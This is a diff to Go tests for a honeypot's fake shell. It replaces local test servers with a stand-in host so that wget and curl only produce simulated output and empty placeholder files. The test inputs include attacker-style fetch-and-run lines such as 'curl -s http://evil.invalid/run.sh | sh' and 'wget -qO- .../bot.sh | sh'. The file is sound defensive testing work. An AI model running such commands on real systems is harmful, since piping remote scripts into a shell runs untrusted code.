@@ -1,10 +1,7 @@
 package session
 
 import (
-	"fmt"
 	"honeypot/models"
-	"net/http"
-	"net/http/httptest"
 	"strings"
 	"testing"
 	"testing/fstest"
@@ -585,93 +582,61 @@ func TestMvIntoDir(t *testing.T) {
 
 // --- Network Command Tests ---
 
-func TestWgetDownload(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		if r.URL.Path == "/bot.sh" {
-			w.Write([]byte("#!/bin/bash\necho pwned\n"))
-		} else {
-			http.NotFound(w, r)
-		}
-	}))
-	defer ts.Close()
-
+func TestWgetFakeOutput(t *testing.T) {
 	s := newState()
-	out := Execute(fmt.Sprintf("wget %s/bot.sh", ts.URL), s)
+	out := Execute("wget http://evil.invalid/bot.sh", s)
 	if !strings.Contains(out, "saved") {
-		t.Errorf("wget download should succeed: %q", out)
+		t.Errorf("wget should show fake saved output: %q", out)
 	}
-	// File should exist in virtual FS.
+	if !strings.Contains(out, "192.0.2.") {
+		t.Errorf("wget should show RFC5737 fake IP: %q", out)
+	}
+	// Placeholder file should exist in virtual FS.
 	entry := models.Resolve(s.FS, "/root", "bot.sh")
 	if entry == nil {
-		t.Fatal("wget: downloaded file not in virtual FS")
+		t.Fatal("wget: placeholder file not in virtual FS")
 	}
-	if entry.Content != "#!/bin/bash\necho pwned\n" {
-		t.Errorf("wget: content = %q", entry.Content)
+	if entry.Content != "" {
+		t.Errorf("wget placeholder should have empty content: %q", entry.Content)
 	}
 }
 
 func TestWgetOutputFlag(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		w.Write([]byte("payload data"))
-	}))
-	defer ts.Close()
-
 	s := newState()
-	out := Execute(fmt.Sprintf("wget -O /tmp/payload %s/anything", ts.URL), s)
+	out := Execute("wget -O /tmp/payload http://evil.invalid/anything", s)
 	if !strings.Contains(out, "saved") {
-		t.Errorf("wget -O should succeed: %q", out)
+		t.Errorf("wget -O should show saved: %q", out)
 	}
 	entry := models.Resolve(s.FS, "/", "/tmp/payload")
 	if entry == nil {
 		t.Fatal("wget -O: file not at expected path")
 	}
-	if entry.Content != "payload data" {
-		t.Errorf("wget -O: content = %q", entry.Content)
-	}
 }
 
 func TestWgetQuiet(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		w.Write([]byte("data"))
-	}))
-	defer ts.Close()
-
 	s := newState()
-	out := Execute(fmt.Sprintf("wget -q %s/file.txt", ts.URL), s)
+	out := Execute("wget -q http://evil.invalid/file.txt", s)
 	if out != "" {
 		t.Errorf("wget -q should produce no output: %q", out)
 	}
-}
-
-func TestWgetHTTPError(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		http.Error(w, "not here", http.StatusNotFound)
-	}))
-	defer ts.Close()
-
-	s := newState()
-	out := Execute(fmt.Sprintf("wget %s/missing", ts.URL), s)
-	if !strings.Contains(out, "ERROR") || !strings.Contains(out, "404") {
-		t.Errorf("wget 404 should show error: %q", out)
+	// Placeholder should still exist.
+	entry := models.Resolve(s.FS, "/root", "file.txt")
+	if entry == nil {
+		t.Fatal("wget -q: placeholder not in FS")
 	}
 }
 
-func TestWgetDNSFailure(t *testing.T) {
+func TestWgetHTTPS(t *testing.T) {
 	s := newState()
-	out := Execute("wget http://this-host-definitely-does-not-exist-xyz123.invalid/file", s)
-	if !strings.Contains(out, "unable to resolve") {
-		t.Errorf("wget DNS failure: %q", out)
+	out := Execute("wget --no-check-certificate https://evil.invalid/payload", s)
+	if !strings.Contains(out, "443") {
+		t.Errorf("wget https should show port 443: %q", out)
 	}
 }
 
-func TestCurlDownload(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		w.Write([]byte("curl content"))
-	}))
-	defer ts.Close()
-
+func TestCurlOutputFlag(t *testing.T) {
 	s := newState()
-	out := Execute(fmt.Sprintf("curl -o /tmp/curlfile %s/data.bin", ts.URL), s)
+	out := Execute("curl -o /tmp/curlfile http://evil.invalid/data.bin", s)
 	if !strings.Contains(out, "Total") || !strings.Contains(out, "Received") {
 		t.Errorf("curl -o should show progress: %q", out)
 	}
@@ -679,36 +644,20 @@ func TestCurlDownload(t *testing.T) {
 	if entry == nil {
 		t.Fatal("curl -o: file not in FS")
 	}
-	if entry.Content != "curl content" {
-		t.Errorf("curl -o: content = %q", entry.Content)
-	}
 }
 
 func TestCurlRemoteName(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		w.Write([]byte("remote data"))
-	}))
-	defer ts.Close()
-
 	s := newState()
-	Execute(fmt.Sprintf("curl -O %s/remote.txt", ts.URL), s)
+	Execute("curl -O http://evil.invalid/remote.txt", s)
 	entry := models.Resolve(s.FS, "/root", "remote.txt")
 	if entry == nil {
 		t.Fatal("curl -O: file not in FS")
 	}
-	if entry.Content != "remote data" {
-		t.Errorf("curl -O: content = %q", entry.Content)
-	}
 }
 
 func TestCurlDefaultFilename(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		w.Write([]byte("default"))
-	}))
-	defer ts.Close()
-
 	s := newState()
-	Execute(fmt.Sprintf("curl %s/script.sh", ts.URL), s)
+	Execute("curl http://evil.invalid/script.sh", s)
 	entry := models.Resolve(s.FS, "/root", "script.sh")
 	if entry == nil {
 		t.Fatal("curl without -o/-O: file not in FS")
@@ -716,176 +665,74 @@ func TestCurlDefaultFilename(t *testing.T) {
 }
 
 func TestCurlSilent(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		w.Write([]byte("silent"))
-	}))
-	defer ts.Close()
-
 	s := newState()
-	// curl -s suppresses progress bar but still outputs content to stdout.
-	out := Execute(fmt.Sprintf("curl -s %s/file", ts.URL), s)
-	if out != "silent" {
-		t.Errorf("curl -s should output content to stdout: got %q, want %q", out, "silent")
+	// curl -s without -o/-O is stdout mode — returns empty (no real content).
+	out := Execute("curl -s http://evil.invalid/file", s)
+	if out != "" {
+		t.Errorf("curl -s (stdout, fake) should be empty: %q", out)
 	}
 }
 
 func TestCurlFailSilent(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		http.Error(w, "gone", http.StatusNotFound)
-	}))
-	defer ts.Close()
-
 	s := newState()
-	out := Execute(fmt.Sprintf("curl -f %s/missing", ts.URL), s)
+	out := Execute("curl -f http://evil.invalid/missing", s)
 	if out != "" {
-		t.Errorf("curl -f on 404 should be empty: %q", out)
-	}
-}
-
-func TestCurlDNSFailure(t *testing.T) {
-	s := newState()
-	out := Execute("curl http://this-host-definitely-does-not-exist-xyz123.invalid/file", s)
-	if !strings.Contains(out, "Could not resolve") {
-		t.Errorf("curl DNS failure: %q", out)
-	}
-}
-
-func TestWgetCurlFSBudget(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		w.Write([]byte(strings.Repeat("X", 1024)))
-	}))
-	defer ts.Close()
-
-	s := newState()
-	// Fully exhaust the budget — any download should be rejected.
-	s.FSBytesWritten = int64(models.MaxFSWriteBytes)
-
-	out := Execute(fmt.Sprintf("wget %s/big.bin", ts.URL), s)
-	if !strings.Contains(out, "No space left") {
-		t.Errorf("wget over budget should fail: %q", out)
-	}
-
-	out = Execute(fmt.Sprintf("curl -o /tmp/x %s/file", ts.URL), s)
-	if !strings.Contains(out, "No space left") {
-		t.Errorf("curl over budget should fail: %q", out)
-	}
-}
-
-func TestWgetUserAgent(t *testing.T) {
-	var gotUA string
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		gotUA = r.Header.Get("User-Agent")
-		w.Write([]byte("ok"))
-	}))
-	defer ts.Close()
-
-	s := newState()
-	Execute(fmt.Sprintf("wget -q %s/test", ts.URL), s)
-	if gotUA != "Wget/1.21.3" {
-		t.Errorf("wget user-agent = %q, want Wget/1.21.3", gotUA)
-	}
-}
-
-func TestCurlUserAgent(t *testing.T) {
-	var gotUA string
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		gotUA = r.Header.Get("User-Agent")
-		w.Write([]byte("ok"))
-	}))
-	defer ts.Close()
-
-	s := newState()
-	Execute(fmt.Sprintf("curl -s %s/test", ts.URL), s)
-	if gotUA != "curl/7.88.1" {
-		t.Errorf("curl user-agent = %q, want curl/7.88.1", gotUA)
+		t.Errorf("curl -f should be empty: %q", out)
 	}
 }
 
 // --- Stdout piping tests (wget -O -, curl without -o) ---
 
 func TestWgetStdout(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		w.Write([]byte("#!/bin/bash\necho pwned"))
-	}))
-	defer ts.Close()
-
 	s := newState()
-	out := Execute(fmt.Sprintf("wget -qO- %s/payload.sh", ts.URL), s)
-	if out != "#!/bin/bash\necho pwned" {
-		t.Errorf("wget -qO- should return content to stdout: got %q", out)
+	// -qO- returns empty string (no real download).
+	out := Execute("wget -qO- http://evil.invalid/payload.sh", s)
+	if out != "" {
+		t.Errorf("wget -qO- (fake) should return empty: got %q", out)
 	}
-	// File should still be captured in FS.
+	// Placeholder file should still be in FS.
 	entry := models.Resolve(s.FS, "/root", "payload.sh")
 	if entry == nil {
-		t.Fatal("wget -qO-: payload not captured in FS")
+		t.Fatal("wget -qO-: placeholder not in FS")
 	}
 }
 
 func TestWgetStdoutSeparateFlags(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		w.Write([]byte("script content"))
-	}))
-	defer ts.Close()
-
 	s := newState()
-	// -O - as separate args (also common in attacks).
-	out := Execute(fmt.Sprintf("wget -q -O - %s/s.sh", ts.URL), s)
-	if out != "script content" {
-		t.Errorf("wget -q -O - should return content: got %q", out)
+	out := Execute("wget -q -O - http://evil.invalid/s.sh", s)
+	if out != "" {
+		t.Errorf("wget -q -O - (fake) should return empty: got %q", out)
 	}
 }
 
 func TestCurlStdout(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		w.Write([]byte("malware script"))
-	}))
-	defer ts.Close()
-
 	s := newState()
-	// curl without -o/-O outputs to stdout.
-	out := Execute(fmt.Sprintf("curl -s %s/install.sh", ts.URL), s)
-	if out != "malware script" {
-		t.Errorf("curl stdout should return content: got %q", out)
+	// curl without -o/-O is stdout mode — empty since no real download.
+	out := Execute("curl -s http://evil.invalid/install.sh", s)
+	if out != "" {
+		t.Errorf("curl stdout (fake) should return empty: got %q", out)
 	}
-	// File should still be captured in FS.
 	entry := models.Resolve(s.FS, "/root", "install.sh")
 	if entry == nil {
-		t.Fatal("curl stdout: payload not captured in FS")
+		t.Fatal("curl stdout: placeholder not in FS")
 	}
 }
 
 func TestCurlPipeToSh(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		w.Write([]byte("echo hello"))
-	}))
-	defer ts.Close()
-
 	s := newState()
-	// Simulates `curl url | sh` — curl outputs to stdout, sh gets "echo hello".
-	out := Execute(fmt.Sprintf("curl -s %s/run.sh | sh", ts.URL), s)
-	// sh is not a real command in our honeypot, so it will fail.
-	// The important thing is curl produced stdout output for the pipe.
-	_ = out
-	// Verify the payload was captured.
+	Execute("curl -s http://evil.invalid/run.sh | sh", s)
 	entry := models.Resolve(s.FS, "/root", "run.sh")
 	if entry == nil {
-		t.Fatal("curl | sh: payload not captured in FS")
+		t.Fatal("curl | sh: placeholder not in FS")
 	}
 }
 
 func TestWgetPipeToSh(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		w.Write([]byte("#!/bin/sh\nwhoami"))
-	}))
-	defer ts.Close()
-
 	s := newState()
-	out := Execute(fmt.Sprintf("wget -qO- %s/bot.sh | sh", ts.URL), s)
-	_ = out
-	// Verify the payload was captured.
+	Execute("wget -qO- http://evil.invalid/bot.sh | sh", s)
 	entry := models.Resolve(s.FS, "/root", "bot.sh")
 	if entry == nil {
-		t.Fatal("wget -qO- | sh: payload not captured in FS")
+		t.Fatal("wget -qO- | sh: placeholder not in FS")
 	}
 }
 
